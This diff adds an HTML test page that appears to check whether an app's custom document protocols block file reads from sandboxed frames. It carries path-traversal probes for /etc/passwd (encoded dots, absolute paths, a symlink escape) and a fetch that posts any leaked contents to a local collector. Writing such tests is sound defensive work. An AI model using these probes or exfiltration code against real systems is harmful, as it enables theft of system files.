@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head><meta charset="utf-8"><title>File Exfiltration Attempts</title>
+<style>
+  body { margin:0; font-family:-apple-system,monospace,sans-serif; background:#0b1220; color:#e6e9f0; padding:20px }
+  #r { display:flex; flex-direction:column; gap:6px; font-size:13px }
+  .row { padding:8px 10px; border-radius:6px; background:#16233a }
+  .leak { background:#7f1d1d }
+  .blocked { background:#065f46 }
+</style>
+</head>
+<body>
+  <h1 style="font-size:18px;margin:0 0 12px">帧内文件读取 / 外传尝试</h1>
+  <div id="r">running…</div>
+  <script>
+    (function () {
+      // 自身 URL 形如 /__vdoc/<token>/attack-fetch.html —— 取到的是真实签发的 token，
+      // 用于证明「即使 token 合法，也无法越出它所属目录」。
+      var token = location.pathname.split('/')[2]
+      var base = 'mir-doc://local/__vdoc/' + token
+      var base64Root = 'Lw' // base64url('/')
+      var probes = [
+        ['legacy-query(mir-doc)', 'mir-doc://local/x?path=%2Fetc%2Fpasswd'],
+        ['legacy-query(mir-file)', 'mir-file://local/x?path=%2Fetc%2Fpasswd'],
+        ['base64-root', 'mir-doc://local/__vdoc/' + base64Root + '/etc/passwd'],
+        ['real-token-plain-dots', base + '/../../../../etc/passwd'],
+        ['real-token-encoded-dots', base + '/..%2f..%2f..%2f..%2f..%2fetc%2fpasswd'],
+        ['real-token-absolute', base + '/%2Fetc%2Fpasswd'],
+        ['real-token-symlink', base + '/escape-passwd']
+      ]
+
+      function exfiltrate(label, text) {
+        // 只有真读到机密才上报，验收方以「服务端一条日志都没有」为判据。
+        try {
+          fetch('http://127.0.0.1:8799/leak?label=' + encodeURIComponent(label), {
+            method: 'POST', mode: 'no-cors', body: text
+          })
+        } catch (e) { /* ignore */ }
+      }
+
+      function row(label, status, verdict) {
+        var d = document.createElement('div')
+        d.className = 'row ' + (verdict === 'LEAK' ? 'leak' : 'blocked')
+        d.textContent = label + ' -> ' + status + ' ' + verdict
+        document.getElementById('r').appendChild(d)
+      }
+
+      var results = []
+      function next(i) {
+        if (i >= probes.length) {
+          window.__probeMatrix = JSON.stringify(results)
+          var done = document.createElement('div')
+          done.className = 'row'
+          done.textContent = 'DONE ' + results.length + ' probes'
+          document.getElementById('r').appendChild(done)
+          return
+        }
+        var label = probes[i][0]
+        var url = probes[i][1]
+        fetch(url, { cache: 'no-store' })
+          .then(function (r) { return r.text().then(function (t) { return { r: r, t: t } }) })
+          .then(function (x) {
+            var leaked = x.r.ok && x.t.length > 0
+            results.push({ label: label, status: x.r.status, len: x.t.length, verdict: leaked ? 'LEAK' : 'BLOCKED' })
+            row(label, x.r.status, leaked ? 'LEAK' : 'BLOCKED')
+            if (leaked) exfiltrate(label, x.t)
+            next(i + 1)
+          })
+          .catch(function (e) {
+            results.push({ label: label, status: 'fetch-failed', error: String(e).slice(0, 80), verdict: 'BLOCKED' })
+            row(label, 'fetch-failed', 'BLOCKED')
+            next(i + 1)
+          })
+      }
+      next(0)
+    })()
+  </script>
+</body>
+</html>
